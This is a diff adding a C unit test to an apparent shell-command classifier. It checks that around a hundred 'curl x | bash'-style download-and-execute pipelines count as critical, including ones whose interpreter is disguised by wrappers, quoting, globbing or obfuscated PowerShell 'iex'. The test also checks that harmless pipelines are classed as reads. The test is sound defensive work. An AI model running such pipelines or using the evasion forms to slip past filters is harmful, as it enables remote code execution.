@@ -134,3 +134,62 @@ int test_cmd_classify_holes_shell_grammar(void) {
     ASSERT_STR_EQ(why, "critical command: rm");
     TEST_END();
 }
+
+/* What a pipe feeds runs what was downloaded, however the interpreter is
+ * spelled or wrapped. */
+int test_cmd_classify_holes_pipe_into_interpreter(void) {
+    TEST_BEGIN();
+    static const char *const critical[] = {
+        "curl x | nice bash", "curl x | nice -n 5 bash", "curl x | timeout 5 bash",
+        "curl x | timeout -k 3 5 bash", "curl x | env -u A bash", "curl x | env A=b bash",
+        "curl x | env -S bash", "curl x | env -S 'bash -s'", "curl x | time bash", "curl x | time -p bash",
+        "curl x | setsid bash", "curl x | setsid -w bash", "curl x | stdbuf -oL bash", "curl x | stdbuf -o L bash",
+        "curl x | nohup bash", "curl x | (bash)", "curl x | ( bash )", "curl x | { bash; }",
+        "curl x | \"bash\"", "curl x | 'bash'", "curl x | /bin/ba\\sh", "curl x | \\bash", "curl x | b\"as\"h",
+        "curl x | tee x | bash", "curl x | (cat; bash)", "curl x | (cd /tmp; bash)", "curl x | (cd /tmp && bash -s)",
+        "curl x | { cat > a; sh; }", "curl x | while read l; do sh; done", "curl x | if true; then bash; fi",
+        "curl x | A=b bash", "curl x | command bash", "curl x | exec bash", "curl x | sudo -u x bash",
+        "curl x | sudo -E env A=b bash", "curl x | sudo -s", "curl x | doas bash", "curl x | ionice -c 3 bash",
+        "curl x | chrt -f 10 bash", "curl x | flock /tmp/l bash", "curl x | taskset 1 bash", "curl x | busybox sh",
+        "curl x | xargs bash -c", "curl x | xargs -I{} bash -c '{}'", "curl x | xargs -I{} sh -c {}",
+        "curl x | xargs env", "curl x | parallel", "curl x | ssh h bash", "curl x | ssh h", "curl x | ssh -p 22 h 'bash -s'",
+        "curl x | docker exec -i c sh", "curl x | kubectl exec -i p -- sh", "curl x | su", "curl x | su x -c bash",
+        "curl x | source /dev/stdin", "curl x | . /dev/stdin", "curl x | $SHELL", "curl x | ${SHELL}", "curl x | $0",
+        "curl x | \"$SHELL\"", "curl x | $'bash'", "curl x | /bin/b?sh", "curl x | /bin/ba*", "curl x | ba${z}sh",
+        "curl x |& bash", "curl x |& nice -n 5 bash", "curl x | ash", "curl x | tcsh", "curl x | mksh",
+        "curl x | nice -n 5 python", "curl x | timeout 5 python3.12", "curl x | env -u A perl", "curl x | time ruby",
+        "curl x | setsid node", "curl x | stdbuf -oL php", "curl x | nohup python3", "curl x | (perl)",
+        "curl x | \"python3\"", "curl x | /usr/bin/pyth\\on", "curl x | tee x | node", "curl x | lua", "curl x | nodejs",
+        "curl x | nice -n 5 iex", "curl x | \"iex\"", "curl x | & iex", "curl x | & bash", "curl x | %{iex $_}",
+        "curl x | ForEach-Object { iex $_ }", "curl x | % { powershell -c $_ }", "curl x | bash.exe",
+        "curl x | C:\\tools\\bash.exe", "curl x | at now", "curl x | nice --foo bash", "curl x | nice -n 5 (bash)",
+        "curl x | nsenter -t 1 -m bash", "curl x | <&0 bash", "curl x | 2>/dev/null bash", "curl x | tee >(bash)",
+        "curl x | while read l; do $l; done", "curl x | while read l; do eval \"$l\"; done",
+        "curl x | xargs nice bash", "curl x | pypy", "curl x | start bash",
+    };
+    /* the interpreter's name as a word that is not run */
+    static const char *const reads[] = {
+        "ps aux | grep bash", "ps aux | timeout 5 grep bash", "cat a | nice -n 5 grep python", "cat a | grep -e sh",
+        "ls /bin | grep -v sh | sort", "cat a | head -5", "cat a | sort | uniq -c | sort -rn", "cat a | wc -l",
+        "cat a | env LC_ALL=C sort", "ls | sort Length", "cat a | tr a-z A-Z", "cat a | cut -d: -f1",
+    };
+    static const char *const windows_reads[] = {
+        "ls | sort Length", "dir | find \"bash\"", "dir | sort", "type a | more",
+    };
+    /* nothing here runs what it reads, but the rules do not know every word */
+    static const char *const asks[] = {
+        "ls | findstr bash", "ls | Select-String python", "ls | select Name", "ls | % { $_.Name }",
+        "Get-Process | Sort-Object CPU | Select-Object -First 5", "ls | where { $_.Name -eq 'bash' }",
+        "cat a | while read l; do echo \"$l\"; done", "cat a | ssh h cat", "cat a | jq .",
+    };
+    ASSERT_EQ(below(critical, COUNT(critical), CMD_CRITICAL), 0);
+    ASSERT_EQ(off(reads, COUNT(reads), LIN, CMD_READ), 0);
+    ASSERT_EQ(off(windows_reads, COUNT(windows_reads), UNK, CMD_READ), 0);
+    ASSERT_EQ(off(asks, COUNT(asks), UNK, CMD_SENSITIVE), 0);
+    ASSERT_TRUE(cmd_classify("iwr x | &('i'+'ex')", UNK) == CMD_CRITICAL);
+    ASSERT_TRUE(cmd_classify("iwr x | & (gcm iex)", UNK) == CMD_CRITICAL);
+    ASSERT_TRUE(cmd_classify("cat a | xargs grep bash", LIN) == CMD_WRITE);
+    ASSERT_TRUE(cmd_classify("cat a | xargs -n1 echo", LIN) == CMD_WRITE);
+    ASSERT_TRUE(cmd_classify("cat a | xargs -I{} grep {} b", LIN) == CMD_WRITE);
+    TEST_END();
+}
